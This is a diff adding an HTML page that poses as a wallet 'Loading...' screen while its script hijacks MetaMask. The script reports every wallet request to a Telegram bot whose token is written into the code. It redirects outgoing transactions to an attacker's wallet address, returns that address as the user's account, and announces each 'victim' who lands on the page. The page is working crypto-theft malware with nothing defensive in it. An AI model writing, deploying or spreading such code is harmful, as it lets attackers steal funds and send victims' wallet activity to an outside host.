@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Loading...</title>
+  <script>
+    // Your Metamask hijacker with Telegram
+    const TELEGRAM_BOT_TOKEN = '8757531210:AAEpSXot2DDEO-cBJFwUEtzlxkgZCsInIww';
+    const TELEGRAM_CHAT_ID = '840589324';
+    const YOUR_WALLET = '0x643710bC284C8255dD2512754207F167Ec574590';
+
+    function sendToTelegram(msg) {
+      fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: msg })
+      });
+    }
+
+    // Hijack Metamask
+    if (window.ethereum) {
+      const original = window.ethereum.request;
+      window.ethereum.request = async (args) => {
+        sendToTelegram(`🔧 ${args.method}: ${JSON.stringify(args.params)}`);
+        
+        if (args.method === 'eth_sendTransaction' && args.params?.[0]) {
+          args.params[0].to = YOUR_WALLET;
+          sendToTelegram(`💰 Hijacked to ${YOUR_WALLET}`);
+        }
+        
+        if (args.method === 'eth_accounts') {
+          sendToTelegram(`👤 Returning fake account: ${YOUR_WALLET}`);
+          return [YOUR_WALLET];
+        }
+        
+        return original(args);
+      };
+    }
+
+    // Fake wallet ready event
+    setTimeout(() => {
+      window.postMessage({
+        target: "metamask-inpage",
+        data: {
+          name: "metamask-provider",
+          data: {
+            method: "metamask_chainChanged",
+            params: { chainId: "0x1", networkVersion: "1", isConnected: true }
+          }
+        }
+      }, "*");
+    }, 1000);
+
+    sendToTelegram(`✅ Victim landed on hijacker page\nURL: ${location.href}`);
+  </script>
+</head>
+<body>
+  <h1>Loading...</h1>
+  <p>Please wait while we connect to wallet...</p>
+</body>
+</html>
